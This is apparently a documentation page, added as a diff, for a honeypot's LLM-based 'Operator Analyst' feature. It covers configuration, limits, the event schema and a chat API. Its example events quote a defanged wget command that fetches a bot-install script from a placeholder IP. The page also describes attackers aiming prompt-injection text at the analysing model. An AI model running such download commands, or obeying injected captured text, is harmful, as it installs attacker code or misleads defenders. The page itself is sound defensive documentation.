@@ -1,0 +1,237 @@
+---
+title: Operator Analyst
+description: Let a language model of your choice explain sessions and captured files to you, and ask it questions over a private API.
+---
+
+The analyst sends recorded sessions and [static analysis](../static-analysis) reports to a language model and records what it answers: a summary, the likely intent, a risk level, MITRE ATT&CK techniques, indicators, and an explanation of decoded payloads.
+
+It works for you, not for the decoys. The result is traced as separate events and is never sent to a honeypot client. The prompts of your LLM decoys do not change. The feature is off by default.
+
+<Callout type="warn" title="Captured input leaves the host">
+The model receives commands, request bodies, and file excerpts that attackers sent, which can include personal data and credentials typed into them. Use the local provider when they must not leave your machine.
+</Callout>
+
+## Choose A Model
+
+You pick the provider and the model. Gideon does not restrict which one.
+
+### A Local Model
+
+`local` talks to an Ollama server. Without further settings it uses `http://127.0.0.1:11434` and the model `llama3`:
+
+```yaml
+core:
+  analyst:
+    enabled: true
+    provider: "local"
+```
+
+Set `host` and `model` to use another server or model. Gideon refuses to start when a decoy listens on the port of a model on the same machine. This matters because the `devops` decoy profile contains an Ollama decoy on port 11434: a decoy there would answer in place of your model.
+
+### An OpenAI-Compatible Provider
+
+`openai` works with any service that offers the chat completions API. This example uses OpenRouter:
+
+```yaml
+core:
+  analyst:
+    enabled: true
+    provider: "openai"
+    host: "${GIDEON_ANALYST_HOST:-https://openrouter.ai/api/v1/chat/completions}"
+    model: "${GIDEON_ANALYST_MODEL}"
+    apiKey: "${GIDEON_ANALYST_API_KEY}"
+```
+
+`host` is the full request URL. The host, model, and key are all required. Each field expands only its own variable, and the key is separate from `OPEN_AI_SECRET_KEY`.
+
+## What Is Analyzed
+
+| Source | When |
+| --- | --- |
+| SSH and Telnet sessions | At the end of the session, after `maxInteractions`, or after `idleTimeoutSeconds` without input |
+| HTTP requests | Requests from one source to one service form a session, which ends after `maxInteractions` or `idleTimeoutSeconds` |
+| Captured files | When a new report appears in `reportsDirectory` |
+
+Login attempts, sessions without a command, and TCP and MCP traffic are not analyzed. Reports that exist when Gideon starts are not explained again, but you can ask about them.
+
+Passwords of login attempts, environment variables, and headers that carry credentials are left out of the prompt. A file is explained only from its report, which contains defanged excerpts. The analyst never opens the file itself.
+
+To explain captured files, run [`gideon analyze`](../static-analysis) as a separate process and set `reportsDirectory` to its report directory.
+
+## Limits And Cost
+
+| Setting | Default | Effect |
+| --- | --- | --- |
+| `maxAnalysesPerMinute` | `6` | Further sessions wait in the queue |
+| `sourceCooldownSeconds` | `300` | After a session of a source IP is queued, its next ones are skipped for this time |
+| `queueSize` | `64` | Sessions are dropped when the queue is full |
+| `maxPromptBytes` | `16384` | Longer input is cut, and the event has `Truncated` set |
+| `maxResponseTokens` | `2048` | Limit sent to the model |
+
+Each session and each file is analyzed at most once. The analyst never slows down a honeypot: when it falls behind, it drops work and counts it.
+
+With [Prometheus](../observability) enabled, `gideon_analyst_analyses_total` counts analyses by `kind` (`session` or `artifact`) and `status`. `gideon_analyst_dropped_total` counts skipped sessions by `reason`: `queue_full`, `cooldown`, `sessions_full`, or `shutdown`.
+
+## Hostile Input
+
+Attackers can write text that is meant for the model. Gideon limits what that can achieve:
+
+- Captured content goes into a block with random markers, and the instructions say that it is data.
+- The model has no tools, and nothing acts on its answer.
+- An answer must match a strict JSON schema. Otherwise the event says `analysis unavailable`.
+- Indicators that the model names are kept only when they occur in the captured data.
+- All text from the model is shortened, stripped of control characters, and defanged.
+
+An attacker can still influence the wording. Treat a summary as a hint, and check it against the recorded session before you act on it.
+
+## Event Contract: Analysis And Enrichment
+
+Events gain two optional fields, `Analysis` and `Enrichment`. Both are omitted when they do not apply, so existing consumers see unchanged events. They appear only on separate events, which reach every output: logs, RabbitMQ, the live event stream, and Cloud reporting.
+
+| `Msg` | Carries | Join with |
+| --- | --- | --- |
+| `Session analysis` | `Analysis` | `ID`, the `ID` of the session. For HTTP it is the `ID` of the first request, and `Analysis.RelatedIDs` lists the others |
+| `Artifact analysis` | `Analysis` and `Artifact` | `Artifact.SHA256` |
+| `IP enrichment` | `Enrichment` | `SourceIp` |
+
+All three have `Status` set to `Stateless`. A session analysis also carries `Protocol`, `SourceIp`, `RemoteAddr`, and `Description`. The other two leave `ID` and `Protocol` empty.
+
+### Analysis
+
+| Field | Type | Present | Meaning |
+| --- | --- | --- | --- |
+| `Status` | string | always | `ok`, or `unavailable` when the model could not be reached or its answer was not valid |
+| `Summary` | string | always | What happened; `analysis unavailable` when `Status` is `unavailable` |
+| `Intent` | string | when `ok` | The likely goal |
+| `Risk` | string | when `ok` | `low`, `medium`, or `high` |
+| `Techniques` | string array | when any | MITRE ATT&CK technique IDs, such as `T1105` or `T1059.004` |
+| `IOCs` | string array | when any | Defanged URLs, IP addresses, domains, and wallets; at most 50. Also filled in when `Status` is `unavailable` |
+| `Payloads` | object array | when any | Decoded payloads: `Encoding` (`base64` or `hex`), `Excerpt`, and `Explanation` |
+| `Provider`, `Model` | string | always | What produced the analysis |
+| `Trigger` | string | sessions | `end`, `idle`, or `limit` |
+| `Interactions` | integer | sessions | Number of commands or requests |
+| `RelatedIDs` | string array | HTTP, when any | Up to 20 further request IDs |
+| `Truncated` | boolean | when true | The model saw only a part of the input |
+
+```json
+{
+  "Msg": "Session analysis",
+  "Status": "Stateless",
+  "Protocol": "SSH",
+  "ID": "7f1c2a52-0d1e-4f0b-9a55-3f1f5d0f7a11",
+  "SourceIp": "192.0.2.10",
+  "Analysis": {
+    "Status": "ok",
+    "Summary": "The client downloaded a shell script and ran it.",
+    "Intent": "Install a bot on the host.",
+    "Risk": "high",
+    "Techniques": ["T1105", "T1059.004"],
+    "IOCs": ["hxxp://198[.]51[.]100[.]7/a.sh", "198[.]51[.]100[.]7"],
+    "Payloads": [
+      {
+        "Encoding": "base64",
+        "Excerpt": "wget hxxp://198[.]51[.]100[.]7/a.sh",
+        "Explanation": "Downloads the script again."
+      }
+    ],
+    "Provider": "local",
+    "Model": "llama3",
+    "Trigger": "end",
+    "Interactions": 4
+  }
+}
+```
+
+### Enrichment
+
+See [IP enrichment](../ip-enrichment) for the lookups behind these fields.
+
+| Field | Type | Meaning |
+| --- | --- | --- |
+| `ASN` | integer | Autonomous system number |
+| `ASOrg` | string | Organization that runs it |
+| `ReverseDNS` | string array | Up to five names; whoever controls the address controls them |
+| `Reputation` | object array | One object per service: `Source` (`abuseipdb` or `greynoise`), `Score` from 0 to 100 when the service has one, and `Categories` |
+
+Every field is omitted when nothing is known. No event is sent when no field has a value.
+
+```json
+{
+  "Msg": "IP enrichment",
+  "Status": "Stateless",
+  "SourceIp": "192.0.2.10",
+  "Enrichment": {
+    "ASN": 64500,
+    "ASOrg": "Example Networks",
+    "ReverseDNS": ["scanner.example.com"],
+    "Reputation": [{ "Source": "abuseipdb", "Score": 87, "Categories": ["tor"] }]
+  }
+}
+```
+
+The examples are shortened, and their values are illustrative. New fields may be added. Escape all values before you display them.
+
+## Operator Chat API
+
+The chat lets your dashboard ask the model a question, optionally about one session or one file. It has its own listener, which is off by default:
+
+```bash
+export GIDEON_ANALYST_TOKEN="$(openssl rand -hex 32)"
+```
+
+```yaml
+core:
+  analyst:
+    enabled: true
+    chat:
+      enabled: true
+      listenAddress: "127.0.0.1:2114"
+      bearerToken: "${GIDEON_ANALYST_TOKEN}"
+```
+
+Gideon refuses to start when the chat is enabled without a token, or when its address overlaps a honeypot service, the Prometheus listener, or the live event stream. Keep it on a loopback or management address, and put a TLS reverse proxy in front of it before crossing a network. There are no CORS headers: call it from the backend of your dashboard, not from the browser.
+
+### Request
+
+`POST /analyst/ask` with `Authorization: Bearer <token>` and `Content-Type: application/json`:
+
+| Field | Type | Required | Meaning |
+| --- | --- | --- | --- |
+| `question` | string | yes | At most 4000 bytes |
+| `sessionId` | string | no | `ID` of a session or HTTP request, while it runs or among the last 500 IDs |
+| `sha256` | string | no | A file that has a report |
+
+```bash
+curl -s http://127.0.0.1:2114/analyst/ask \
+  -H "Authorization: Bearer $GIDEON_ANALYST_TOKEN" \
+  -H "Content-Type: application/json" \
+  -d '{"question": "What did this client try to install?", "sessionId": "7f1c2a52-0d1e-4f0b-9a55-3f1f5d0f7a11"}'
+```
+
+### Response
+
+```json
+{
+  "answer": "It tried to install a script from hxxp://198[.]51[.]100[.]7/a.sh.",
+  "provider": "local",
+  "model": "llama3",
+  "sessionId": "7f1c2a52-0d1e-4f0b-9a55-3f1f5d0f7a11"
+}
+```
+
+`sessionId` and `sha256` repeat the request and are omitted when it had none. The answer is plain text; escape it before display. The API keeps no conversation: send the context you need with each question.
+
+| Status | Meaning |
+| --- | --- |
+| `200` | The model answered |
+| `400` | Invalid JSON, an unknown field, or a field that is not valid |
+| `401` | The token is missing or wrong |
+| `404` | The session or report is not known |
+| `405` | The method is not `POST` |
+| `413` | The body is larger than 16 KiB |
+| `415` | The content type is not `application/json` |
+| `429` | More than `chat.requestsPerMinute` requests; retry after the `Retry-After` seconds |
+| `502` | The model could not be reached or its answer was not valid |
+| `503` | Two questions are already being answered; retry after the `Retry-After` seconds |
+
+Except for `401`, errors have a JSON body with one `error` string. A request to the model may take up to 20 seconds.
